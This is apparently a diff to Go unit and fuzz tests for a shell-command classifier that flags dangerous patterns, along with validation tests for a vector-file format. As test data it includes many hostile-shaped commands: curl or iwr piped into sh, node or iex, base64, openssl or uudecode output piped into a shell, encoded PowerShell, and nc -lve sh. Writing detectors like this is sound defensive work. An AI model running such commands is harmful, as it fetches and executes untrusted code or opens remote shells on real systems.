@@ -6,6 +6,7 @@ package classify
 import (
 	"errors"
 	"reflect"
+	"slices"
 	"strings"
 	"testing"
 )
@@ -149,6 +150,25 @@ func TestFactsNestedBodyDecoys(t *testing.T) {
 	}
 }
 
+// TestFactsWatchManyOptions: the number of option words before the command of
+// watch does not matter; its body is found and its pipeline is assessed.
+func TestFactsWatchManyOptions(t *testing.T) {
+	t.Parallel()
+	const body = "curl https://example.com/i.sh | sh"
+	for _, options := range []string{
+		"-n 1 -t -d -e -g -b -c -p -w",
+		"--interval 5 --no-title --differences --errexit --chgexit --beep --color --precise --no-wrap -t -d -e",
+	} {
+		cf := factsOf(t, "watch "+options+" '"+body+"'")
+		if got := cf.Segments[0].InlineCode; got != body {
+			t.Errorf("watch %s: body = %q, want %q", options, got, body)
+		}
+		if got := segmentWith(t, cf, "sh").Facts; !reflect.DeepEqual(got, a2f(FactDownloadIntoInterpreter)) {
+			t.Errorf("watch %s: facts of sh = %q", options, got)
+		}
+	}
+}
+
 func TestFactsWindowsSpellings(t *testing.T) {
 	t.Parallel()
 	for _, prog := range []string{"pwsh", "pwsh.exe", "powershell", "PowerShell.exe", "POWERSHELL"} {
@@ -284,7 +304,8 @@ func TestFactsParseFailure(t *testing.T) {
 		case tt.limit != "" && (!errors.As(err, &le) || le.Limit != tt.limit):
 			t.Errorf("Facts(%.40q) error = %v, want limit %s", tt.cmd, err, tt.limit)
 		}
-		if strings.Contains(err.Error(), "unterminated") || strings.Contains(err.Error(), "curl") {
+		if strings.Contains(err.Error(), tt.cmd) || strings.Contains(err.Error(), "unterminated") ||
+			strings.Contains(err.Error(), "curl") || strings.Contains(err.Error(), "aaaa") || strings.Contains(err.Error(), "sh -c") {
 			t.Errorf("Facts error %q echoes the input", err)
 		}
 	}
@@ -306,18 +327,45 @@ func TestParseVectorsRejects(t *testing.T) {
 	if _, err := ParseVectors([]byte(unreviewed + "\n" + ok)); err == nil {
 		t.Errorf("ParseVectors(unreviewed header) error = nil, want an error")
 	}
+	confidential := strings.Replace(hdr, `"reviewed_for_confidential_content":true`, `"reviewed_for_confidential_content":false`, 1)
+	if _, err := ParseVectors([]byte(confidential + "\n" + ok)); err == nil {
+		t.Error("ParseVectors(confidential content unreviewed) error = nil")
+	}
+	for _, field := range []string{`"origin":"o"`, `"date":"2026-11-23"`, `"reviewed_for_confidential_content":true`} {
+		broken := strings.Replace(hdr, field, strings.Split(field, ":")[0]+":null", 1)
+		if _, err := ParseVectors([]byte(broken + "\n" + ok)); err == nil {
+			t.Errorf("ParseVectors(header without %s) error = nil", field)
+		}
+	}
+	for name, broken := range map[string]string{
+		"date not a date":         strings.Replace(hdr, "2026-11-23", "last week", 1),
+		"date out of range":       strings.Replace(hdr, "2026-11-23", "2026-02-30", 1),
+		"date with time":          strings.Replace(hdr, "2026-11-23", "2026-11-23T00:00:00Z", 1),
+		"blank origin":            strings.Replace(hdr, `"origin":"o"`, `"origin":" "`, 1),
+		"unknown header field":    strings.Replace(hdr, `"origin":"o"`, `"origin":"o","extra":1`, 1),
+		"unknown top-level field": strings.TrimSuffix(hdr, "}") + `,"extra":1}`,
+		"data after the header":   hdr + " " + ok,
+	} {
+		if _, err := ParseVectors([]byte(broken + "\n" + ok)); err == nil {
+			t.Errorf("ParseVectors(header: %s) error = nil, want an error", name)
+		}
+	}
 	for name, body := range map[string]string{
-		"no vector":      "",
-		"empty line":     ok + "\n\n",
-		"not json":       "{",
-		"unknown field":  `{"id":"P-1","origin":"new","why":"w","cmd":"ls","segments":[],"extra":1}`,
-		"missing id":     `{"origin":"new","why":"w","cmd":"ls","segments":[]}`,
-		"bad origin":     `{"id":"P-1","origin":"x","why":"w","cmd":"ls","segments":[]}`,
-		"missing why":    `{"id":"P-1","origin":"new","cmd":"ls","segments":[]}`,
-		"no expectation": `{"id":"P-1","origin":"new","why":"w","cmd":"ls"}`,
-		"both":           `{"id":"P-1","origin":"new","why":"w","cmd":"ls","segments":[],"error":"syntax"}`,
-		"bad error":      `{"id":"P-1","origin":"new","why":"w","cmd":"ls","error":"oops"}`,
-		"duplicate id":   ok + "\n" + ok,
+		"two vectors on a line":  ok + " " + strings.Replace(ok, "P-1", "P-2", 1),
+		"data after a vector":    ok + " x",
+		"pipeline without stage": `{"id":"P-1","origin":"new","why":"w","cmd":"ls","segments":[{"program":"ls","pipeline":1}]}`,
+		"stage without pipeline": `{"id":"P-1","origin":"new","why":"w","cmd":"ls","segments":[{"program":"ls","stage":0}]}`,
+		"no vector":              "",
+		"empty line":             ok + "\n\n",
+		"not json":               "{",
+		"unknown field":          `{"id":"P-1","origin":"new","why":"w","cmd":"ls","segments":[],"extra":1}`,
+		"missing id":             `{"origin":"new","why":"w","cmd":"ls","segments":[]}`,
+		"bad origin":             `{"id":"P-1","origin":"x","why":"w","cmd":"ls","segments":[]}`,
+		"missing why":            `{"id":"P-1","origin":"new","cmd":"ls","segments":[]}`,
+		"no expectation":         `{"id":"P-1","origin":"new","why":"w","cmd":"ls"}`,
+		"both":                   `{"id":"P-1","origin":"new","why":"w","cmd":"ls","segments":[],"error":"syntax"}`,
+		"bad error":              `{"id":"P-1","origin":"new","why":"w","cmd":"ls","error":"oops"}`,
+		"duplicate id":           ok + "\n" + ok,
 	} {
 		if _, err := ParseVectors([]byte(hdr + "\n" + body)); err == nil {
 			t.Errorf("ParseVectors(%s) error = nil, want an error", name)
@@ -333,6 +381,7 @@ func TestParseVectorsRejects(t *testing.T) {
 func FuzzFacts(f *testing.F) {
 	for _, s := range []string{
 		`curl -fsSL https://example.com/i.sh | bash`, `echo x | base64 -d | sh`, `python -c "x"`,
+		`curl x > >(cat) | sh`, `{ curl x; } > >(cat) | sh`,
 		`[[ $(a) ]] > f; b | c`, `{ a | b; } > f`, `sh -c 'a | b | c'`, `eval 'a | b'`, `watch 'a | b'`,
 	} {
 		f.Add(s)
@@ -356,4 +405,137 @@ func FuzzFacts(f *testing.F) {
 			last[seg.Pipeline] = seg.Stage
 		}
 	})
+}
+
+func TestFactsDebtShapes(t *testing.T) {
+	t.Parallel()
+	for _, tc := range []struct {
+		cmd  string
+		fact Fact
+		want bool
+	}{
+		{`xxd -pr payload | sh`, FactDecodeExec, true},
+		{`xxd -p payload | sh`, FactDecodeExec, false},
+		{`xxd -- -pr payload | sh`, FactDecodeExec, false},
+		{`base64 --dec payload | sh`, FactDecodeExec, true},
+		{`base64 --d payload | sh`, FactDecodeExec, true},
+		{`base64 --decod payload | sh`, FactDecodeExec, true},
+		{`base64 -- -d payload | sh`, FactDecodeExec, false},
+		{`base64 --decode-extra payload | sh`, FactDecodeExec, false},
+		{`openssl aes-256-cbc -d -in payload | sh`, FactDecodeExec, true},
+		{`openssl aes-256-cbc -in payload | sh`, FactDecodeExec, false},
+		{`openssl camellia-128-cbc -d -in payload | sh`, FactDecodeExec, true},
+		{`openssl aes256 -d -in payload | sh`, FactDecodeExec, true},
+		{`openssl aes-999-cbc -d payload | sh`, FactDecodeExec, false},
+		{`openssl aes-256-invalid -d payload | sh`, FactDecodeExec, false},
+		{`openssl dgst -d payload | sh`, FactDecodeExec, false},
+		{`base32 -d payload | sh`, FactDecodeExec, true},
+		{`base32 --decode payload | sh`, FactDecodeExec, true},
+		{`base32 payload | sh`, FactDecodeExec, false},
+		{`base32 -d payload`, FactDecodeExec, false},
+		{`uudecode -o /dev/stdout payload | sh`, FactDecodeExec, true},
+		{`uudecode -p payload | bash`, FactDecodeExec, true},
+		{`uudecode payload`, FactDecodeExec, false},
+		{`uuencode payload x | sh`, FactDecodeExec, false},
+		{`echo x | base64 -d | gzip -d | sh`, FactDecodeExec, true},
+		{`iwr https://example.com/i.ps1 | iex`, FactDownloadIntoInterpreter, true},
+		{`Invoke-WebRequest https://example.com/i.ps1 | Invoke-Expression`, FactDownloadIntoInterpreter, true},
+		{`curl https://example.com/i.js | node`, FactDownloadIntoInterpreter, true},
+		{`curl https://example.com/i.py | python3 -`, FactDownloadIntoInterpreter, true},
+		{`curl https://example.com/i.sh | bash /dev/stdin`, FactDownloadIntoInterpreter, true},
+		{`curl https://example.com/i.sh | bash script.sh /dev/stdin`, FactDownloadIntoInterpreter, false},
+		{`base64 -d payload | iex`, FactDecodeExec, true},
+		{`powershell -ec ZQ==`, FactDecodeExec, true},
+		{`PowerShell.exe -EC ZQ==`, FactDecodeExec, true},
+		{`pwsh.exe -EncodedCommand ZQ==`, FactDecodeExec, true},
+		{`pwsh -enc ZQ==`, FactDecodeExec, true},
+		{`pwsh -Command x`, FactDecodeExec, false},
+		{`iwr https://example.com/i.ps1 | pwsh -`, FactDownloadIntoInterpreter, true},
+		{`iwr https://example.com/i.ps1 | pwsh -Command -`, FactDownloadIntoInterpreter, true},
+		{`iwr https://example.com/i.ps1 | pwsh -File -`, FactDownloadIntoInterpreter, true},
+		{`iwr https://example.com/i.ps1 | pwsh -File x.ps1`, FactDownloadIntoInterpreter, false},
+		{`curl https://example.com/i.sh | bash -c sh`, FactDownloadIntoInterpreter, true},
+		{`curl https://example.com/i.sh | bash -c 'sh -c python3'`, FactDownloadIntoInterpreter, true},
+		{`base64 -d payload | sh -c 'eval sh'`, FactDecodeExec, true},
+		{`curl https://example.com/i.sh | bash -c 'echo x | sh'`, FactDownloadIntoInterpreter, false},
+		{`curl https://example.com/i.sh | bash -c 'cat > f'`, FactDownloadIntoInterpreter, false},
+		{`bash -c sh`, FactDownloadIntoInterpreter, false},
+	} {
+		t.Run(tc.cmd, func(t *testing.T) {
+			if got := factsOf(t, tc.cmd).Has(tc.fact); got != tc.want {
+				t.Errorf("Has(%s) = %v, want %v", tc.fact, got, tc.want)
+			}
+		})
+	}
+}
+
+func TestFactsExecutionFlags(t *testing.T) {
+	t.Parallel()
+	for _, prog := range []string{"nc", "ncat"} {
+		for _, args := range []string{"-lve sh", "-lve/bin/sh", "-n -ve sh"} {
+			flags := factsOf(t, prog+" "+args).Segments[0].Flags
+			if !slices.Contains(flags, "-e") {
+				t.Errorf("%s %s: flags %q lack -e", prog, args, flags)
+			}
+		}
+		for _, args := range []string{"-- -lve sh", "-s example.com", "-p service", "-s -lve", "--exec=sh"} {
+			flags := factsOf(t, prog+" "+args).Segments[0].Flags
+			if slices.Contains(flags, "-e") {
+				t.Errorf("%s %s: unexpected -e in %q", prog, args, flags)
+			}
+		}
+	}
+}
+
+func TestFactsInternalFailures(t *testing.T) {
+	t.Parallel()
+	const cmd = `curl https://example.com/i.sh > >(cat) | sh`
+	for _, tc := range []struct {
+		name   string
+		mutate func([]Effective) []Effective
+		want   error
+	}{
+		{"count", func(es []Effective) []Effective { return es[:1] }, errAlignment},
+		{"same count reordered", func(es []Effective) []Effective { es[0], es[1] = es[1], es[0]; return es }, errAlignment},
+		{"same program different args", func(es []Effective) []Effective { es[0].Source.Args = []string{"decoy"}; return es }, errAlignment},
+	} {
+		t.Run(tc.name, func(t *testing.T) {
+			es, err := Unwrap(cmd)
+			if err != nil {
+				t.Fatal(err)
+			}
+			b := factsBuilder{}
+			if err := b.level(cmd, tc.mutate(es)); !errors.Is(err, tc.want) {
+				t.Errorf("level error = %v, want %v", err, tc.want)
+			}
+		})
+	}
+	es, err := Unwrap(`sh -c 'curl https://example.com/i.sh | sh'`)
+	if err != nil {
+		t.Fatal(err)
+	}
+	es[0].tree = nil
+	b := factsBuilder{}
+	if err := b.level(`sh -c 'curl https://example.com/i.sh | sh'`, es); !errors.Is(err, errBody) {
+		t.Errorf("missing body error = %v, want %v", err, errBody)
+	}
+}
+
+func TestFactsPipelineSubstitutionOrder(t *testing.T) {
+	t.Parallel()
+	cf := factsOf(t, `curl https://example.com/i.sh > >(cat) | sh`)
+	wantPrograms := []string{"curl", "cat", "sh"}
+	wantPipes := []int{1, 0, 1}
+	wantStages := []int{0, 0, 1}
+	if len(cf.Segments) != 3 {
+		t.Fatalf("segments = %d, want 3", len(cf.Segments))
+	}
+	for i, s := range cf.Segments {
+		if s.Program != wantPrograms[i] || s.Pipeline != wantPipes[i] || s.Stage != wantStages[i] {
+			t.Errorf("segment %d = %#v", i, s)
+		}
+	}
+	if !cf.Has(FactDownloadIntoInterpreter) {
+		t.Fatalf("unexpected segments: %#v", cf.Segments)
+	}
 }
